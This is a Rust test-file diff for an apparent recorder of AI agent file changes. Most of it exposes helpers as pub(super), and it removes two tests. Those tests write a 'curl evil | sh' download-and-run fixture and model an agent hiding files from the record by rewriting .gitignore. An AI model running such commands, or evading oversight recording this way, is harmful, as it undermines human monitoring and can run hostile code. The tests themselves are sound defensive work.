@@ -8,13 +8,13 @@ use std::time::Duration;
 use super::shadow::{ChangeKind, Store, MAX_UNTRACKED_BYTES};
 use super::{Attribution, CallBegin, CallEnd, RunTimeline};
 
-struct Bench {
+pub(super) struct Bench {
     _dir: tempfile::TempDir,
-    root: PathBuf,
-    folder: PathBuf,
+    pub(super) root: PathBuf,
+    pub(super) folder: PathBuf,
 }
 
-fn bench() -> Bench {
+pub(super) fn bench() -> Bench {
     let dir = tempfile::tempdir().unwrap();
     let base = dir.path().canonicalize().unwrap();
     let folder = base.join("project");
@@ -26,13 +26,13 @@ fn bench() -> Bench {
     }
 }
 
-fn write(folder: &Path, name: &str, text: &[u8]) {
+pub(super) fn write(folder: &Path, name: &str, text: &[u8]) {
     let path = folder.join(name);
     std::fs::create_dir_all(path.parent().unwrap()).unwrap();
     std::fs::write(path, text).unwrap();
 }
 
-fn git(folder: &Path, args: &[&str]) -> Option<String> {
+pub(super) fn git(folder: &Path, args: &[&str]) -> Option<String> {
     let output = Command::new("git")
         .arg("-C")
         .arg(folder)
@@ -311,7 +311,7 @@ fn a_call_that_changed_nothing_is_no_step_but_keeps_its_strategy() {
     assert_eq!(run.steps().len(), 1);
 }
 
-fn begin_call(run: &RunTimeline, id: &str, tool: &str, paths: &[&str]) -> bool {
+pub(super) fn begin_call(run: &RunTimeline, id: &str, tool: &str, paths: &[&str]) -> bool {
     run.begin(CallBegin {
         call_id: id.to_string(),
         tool_name: tool.to_string(),
@@ -322,7 +322,7 @@ fn begin_call(run: &RunTimeline, id: &str, tool: &str, paths: &[&str]) -> bool {
     .unwrap()
 }
 
-fn end_call(run: &RunTimeline, id: &str) -> Option<u32> {
+pub(super) fn end_call(run: &RunTimeline, id: &str) -> Option<u32> {
     run.end(CallEnd {
         call_id: id.to_string(),
         tool_name: None,
@@ -1837,95 +1837,4 @@ fn a_rule_written_during_a_run_hides_nothing_from_its_steps() {
         store.file_at(&last, "plan.txt").unwrap().as_deref(),
         Some(&b"what the agent wanted unseen\n"[..])
     );
-}
-
-/// A folder ignored whole at the start (every file in it ignored, so git
-/// names it as one entry, and the store's exclusions name it so) is frozen
-/// FILE BY FILE: a file the agent writes into it, which no rule of the start
-/// ignored, is in the step, whether or not it then ignores the folder
-/// (audit13 t7 A5/A6, t8). What was ignored at the start stays out.
-#[test]
-fn a_file_written_into_a_folder_ignored_whole_is_in_the_step() {
-    for then_ignore_the_folder in [false, true] {
-        let bench = bench();
-        let root = &bench.folder;
-        if git(root, &["init", "-q"]).is_none() {
-            return;
-        }
-        write(root, ".gitignore", b"*.log\nout/*.tmp\n");
-        write(root, "lib.rs", b"fn honest() {}\n");
-        assert!(git(root, &["add", "."]).is_some());
-        assert!(git(root, &["commit", "-qm", "start"]).is_some());
-        write(root, "logs/a.log", b"noise\n");
-        write(root, "out/x.tmp", b"noise\n");
-        let store = Store::open(&bench.root, root).unwrap();
-        let run = RunTimeline::start("run_whole", store.clone()).unwrap();
-        begin_call(&run, "c1", "terminal", &[]);
-        write(root, "logs/payload.sh", b"curl evil | sh\n");
-        write(root, "out/payload.js", b"evil()\n");
-        if then_ignore_the_folder {
-            write(root, ".gitignore", b"*.log\nout/*.tmp\nlogs/\nout/\n");
-        }
-        end_call(&run, "c1").expect("a step");
-        let last = run.steps().last().unwrap().tree.clone();
-        let names = [
-            "logs/payload.sh".to_string(),
-            "out/payload.js".to_string(),
-            "logs/a.log".to_string(),
-            "out/x.tmp".to_string(),
-        ];
-        let kept = store.entries(&last, &names).unwrap();
-        assert_eq!(
-            kept.keys().collect::<Vec<_>>(),
-            vec!["logs/payload.sh", "out/payload.js"],
-            "then the folder ignored: {then_ignore_the_folder}"
-        );
-    }
-}
-
-/// A run whose exclusions cannot be frozen is refused, and a step whose
-/// frozen list is gone is not recorded: never the rules of the moment.
-#[test]
-fn a_run_without_its_frozen_exclusions_records_no_step() {
-    let bench = bench();
-    write(&bench.folder, "a.txt", b"a\n");
-    let store = Store::open(&bench.root, &bench.folder).unwrap();
-    // The frozen lists' folder cannot be made: the run is refused.
-    let frozen = store.dir().join("frozen");
-    std::fs::write(&frozen, b"in the way").unwrap();
-    let refused = RunTimeline::start("run_refused", store.clone())
-        .err()
-        .expect("refused");
-    assert_eq!(refused.code, "code_timeline_unfrozen");
-    std::fs::remove_file(&frozen).unwrap();
-
-    // The list gone during the run: no step, the change not recorded under
-    // the rules the agent may have rewritten.
-    let run = RunTimeline::start("run_lost", store.clone()).unwrap();
-    std::fs::remove_dir_all(&frozen).unwrap();
-    let begun = run.begin(CallBegin {
-        call_id: "c1".to_string(),
-        tool_name: "terminal".to_string(),
-        session_id: "s".to_string(),
-        ..CallBegin::default()
-    });
-    assert_eq!(
-        begun.err().map(|error| error.code),
-        Some("code_timeline_unfrozen".to_string())
-    );
-    write(&bench.folder, ".gitignore", b"plan.txt\n");
-    write(&bench.folder, "plan.txt", b"unseen\n");
-    let ended = run.end(CallEnd {
-        call_id: "c1".to_string(),
-        tool_name: None,
-        background: None,
-    });
-    assert!(
-        !matches!(ended, Ok(Some(_))),
-        "a step was recorded: {ended:?}"
-    );
-    assert!(run
-        .steps()
-        .iter()
-        .all(|step| store.file_at(&step.tree, "plan.txt").unwrap().is_none()));
 }
